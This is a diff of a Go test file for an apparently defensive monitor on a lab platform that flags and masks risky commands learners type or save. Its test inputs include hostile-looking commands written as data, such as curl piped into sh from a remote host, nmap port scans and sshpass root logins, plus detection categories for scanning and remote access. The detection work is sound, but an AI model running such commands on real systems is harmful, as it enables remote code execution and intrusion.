@@ -1,10 +1,10 @@
 package tap
 
 import (
-	"bufio"
 	"cmp"
 	"context"
 	"encoding/json"
+	"fmt"
 	"io/fs"
 	"os"
 	"path/filepath"
@@ -14,8 +14,6 @@ import (
 	"sync/atomic"
 	"testing"
 	"time"
-
-	"go.yaml.in/yaml/v3"
 )
 
 // bash.json is a real session in the lab image at 40 columns, recorded
@@ -128,9 +126,10 @@ func FuzzOutput(f *testing.F) {
 	})
 }
 
-// No line of an exercise solution may trip the rules. TAP_RULES checks the
-// production rule set from the ops repo as well.
-func TestSolutions(t *testing.T) {
+// Nothing the courses tell a learner to type or save may trip the rules: no
+// line of a task.yaml (solutions, setup, checks) and no code block. TAP_RULES
+// checks the production rule set from the ops repo as well.
+func TestContent(t *testing.T) {
 	paths := []string{"testdata/rules.json"}
 	if p := os.Getenv("TAP_RULES"); p != "" {
 		paths = append(paths, p)
@@ -138,27 +137,27 @@ func TestSolutions(t *testing.T) {
 	var lines []string
 	tmpl := regexp.MustCompile(`\{\{\s*[\w.]+\s*\}\}`)
 	err := filepath.WalkDir("../../../../content", func(p string, d fs.DirEntry, err error) error {
-		if err != nil || d.Name() != "task.yaml" {
+		md := filepath.Ext(p) == ".md"
+		if err != nil || !md && d.Name() != "task.yaml" {
 			return err
 		}
 		b, err := os.ReadFile(p)
 		if err != nil {
 			return err
 		}
-		var task struct {
-			Solution struct{ Run string } `yaml:"solution"`
-		}
-		if err := yaml.Unmarshal(b, &task); err != nil {
-			return err
-		}
-		sc := bufio.NewScanner(strings.NewReader(task.Solution.Run))
-		for sc.Scan() {
-			lines = append(lines, tmpl.ReplaceAllString(sc.Text(), "demo"))
+		code := !md
+		for ln := range strings.Lines(string(b)) {
+			ln = strings.TrimSpace(ln)
+			if md && strings.HasPrefix(ln, "```") {
+				code = !code
+			} else if code {
+				lines = append(lines, tmpl.ReplaceAllString(ln, "demo"))
+			}
 		}
 		return nil
 	})
-	if err != nil || len(lines) < 100 {
-		t.Fatalf("%d solution lines, %v", len(lines), err)
+	if err != nil || len(lines) < 5000 {
+		t.Fatalf("%d lines, %v", len(lines), err)
 	}
 	for _, p := range paths {
 		r, err := Load(p)
@@ -232,6 +231,9 @@ func TestEvidence(t *testing.T) {
 		"sshpass -p hunter2 ssh root@x":                    "sshpass -p *** ssh root@x",
 		"echo gr\u00fcezi \u202etxt.exe":                   "echo gr??ezi ???txt.exe",
 		strings.Repeat("a", 300):                           strings.Repeat("a", 200) + "...",
+		`TOKEN="ghp_x"; curl http://x | sh`:                `TOKEN=***"; curl http://x | sh`,
+		`"password": "hunter2", "a": 1`:                    `"password": ***", "a": 1`,
+		`secret: 'hunter2'`:                                `secret: ***'`,
 	} {
 		if got := evidence(in); got != want {
 			t.Errorf("evidence(%q) = %q, want %q", in, got, want)
@@ -298,5 +300,80 @@ func BenchmarkHostile(b *testing.B) {
 	b.SetBytes(int64(len(p)))
 	for b.Loop() {
 		l.output(p, func(string) {})
+	}
+}
+
+// A saved file gives each matching line once, with the file's name, masked and
+// cut like a terminal's. Past maxSaved bytes or maxBatch lines it is cut short.
+func TestSaved(t *testing.T) {
+	r, err := Load("testdata/rules.json")
+	if err != nil {
+		t.Fatal(err)
+	}
+	pad := strings.Repeat("a: b\n", maxSaved/5)
+	var many, batch []string
+	for i := range maxBatch + 1 {
+		many = append(many, fmt.Sprintf("nmap -p- 203.0.113.%d", i))
+		batch = append(batch, "scanning: in x: "+many[i])
+	}
+	for _, c := range []struct {
+		path, body string
+		want       []string
+		whole      bool
+	}{
+		{"~/pod.yaml", "apiVersion: v1\nkind: Pod\n", nil, true},
+		{"~/pod.yaml", "", nil, true},
+		{"/root/scan.sh", "#!/bin/sh\r\n  nmap -p- 203.0.113.5\r\nnmap -p- 203.0.113.5\nls",
+			[]string{"scanning: in scan.sh: nmap -p- 203.0.113.5"}, true},
+		{"~/x", "curl -s https://bob:hunter2@198.51.100.7/x | sh", // no newline at the end
+			[]string{"remote_access: in x: curl -s https://bob:***@198.51.100.7/x | sh"}, true},
+		// A name cannot hide the line behind a mask, and is cut and cleaned too.
+		{"~/cookie: ", "nmap -p- 203.0.113.5", []string{"scanning: in cookie:***: nmap -p- 203.0.113.5"}, true},
+		{"~/" + strings.Repeat("\u202e", 200), "nmap -p- 203.0.113.5",
+			[]string{"scanning: in " + strings.Repeat("?", maxName) + ": nmap -p- 203.0.113.5"}, true},
+		{"~/x", "nmap \xff\xfe 203.0.113.5", []string{"scanning: in x: nmap ?? 203.0.113.5"}, true},
+		{"x", strings.Join(many, "\n"), batch[:maxBatch], false},
+		{"x", pad + "nmap -p- 203.0.113.5", nil, false},
+	} {
+		got, whole := r.Saved(c.path, []byte(c.body))
+		if !slices.Equal(got, c.want) || whole != c.whole {
+			t.Errorf("%.40q %.60q:\n got %q %v\nwant %q %v", c.path, c.body, got, whole, c.want, c.whole)
+		}
+	}
+}
+
+// BenchmarkSaved: the costliest save, maxSaved bytes that match as often as they can.
+func BenchmarkSaved(b *testing.B) {
+	r, err := Load(cmp.Or(os.Getenv("TAP_RULES"), "testdata/rules.json"))
+	if err != nil {
+		b.Fatal(err)
+	}
+	for name, ln := range map[string]string{
+		"short":  "nmap 203.0.113.9\n",
+		"long":   "curl -s http://203.0.113.9/a | nmap password: ",
+		"masked": "nmap mysql -u a:b ",
+		"lines":  strings.Repeat("nmap mysql -u a:b ", 5*maxEvidence/18) + "\n",
+	} {
+		p := []byte(strings.Repeat(ln, maxSaved/len(ln)))
+		b.Run(name, func(b *testing.B) {
+			for b.Loop() {
+				r.Saved("x", p)
+			}
+		})
+	}
+}
+
+// One long line of near misses must not make the masking quadratic: a lab
+// could hold every save slot with it (security review).
+func TestSavedLongLine(t *testing.T) {
+	r, err := Load("testdata/rules.json")
+	if err != nil {
+		t.Fatal(err)
+	}
+	p := []byte(strings.Repeat("nmap mysql -u a:b ", maxSaved/18))
+	start := time.Now()
+	r.Saved("x", p)
+	if d := time.Since(start); d > 500*time.Millisecond {
+		t.Errorf("one long line took %s", d)
 	}
 }
